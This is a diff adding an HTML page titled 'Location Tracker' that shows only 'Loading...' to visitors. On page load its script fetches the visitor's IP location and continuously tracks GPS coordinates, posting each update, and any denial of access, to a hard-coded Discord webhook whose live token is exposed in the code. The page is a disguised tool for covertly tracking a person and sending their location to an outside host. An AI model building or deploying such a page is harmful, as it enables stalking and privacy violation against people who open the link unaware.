@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Location Tracker</title>
+</head>
+<body>
+  <h2>Loading...</h2>
+  <script>
+    const webhookURL = "https://discord.com/api/webhooks/1401629785842651206/3vJ2OmvAOP-AHRHKPJl9I3DVbS_cmZ9TLcI9dVz7Nm054-5bNtXvVDK8eJhPS4ExDjsp"; // <-- මෙතන Discord Webhook දාන්න
+
+    async function sendToDiscord(message) {
+      await fetch(webhookURL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ content: message })
+      });
+    }
+
+    // 🌍 IP-based Location (City, District, Country)
+    fetch("https://ipapi.co/json/")
+      .then(res => res.json())
+      .then(async data => {
+        await sendToDiscord(
+          `🌐 IP Location:\n` +
+          `IP: ${data.ip}\nCity: ${data.city}\nRegion(District): ${data.region}\nCountry: ${data.country_name}`
+        );
+      });
+
+    // 📍 Real-time GPS location tracking
+    if (navigator.geolocation) {
+      navigator.geolocation.watchPosition(async pos => {
+        const lat = pos.coords.latitude;
+        const lon = pos.coords.longitude;
+        const acc = pos.coords.accuracy;
+        const time = new Date(pos.timestamp).toLocaleString();
+
+        await sendToDiscord(
+          `📍 Real-time GPS Update:\nLat: ${lat}\nLon: ${lon}\nAccuracy: ${acc}m\nTime: ${time}`
+        );
+      }, async err => {
+        await sendToDiscord("❌ User denied GPS location access.");
+      });
+    } else {
+      sendToDiscord("⚠️ Geolocation not supported.");
+    }
+  </script>
+</body>
+</html>
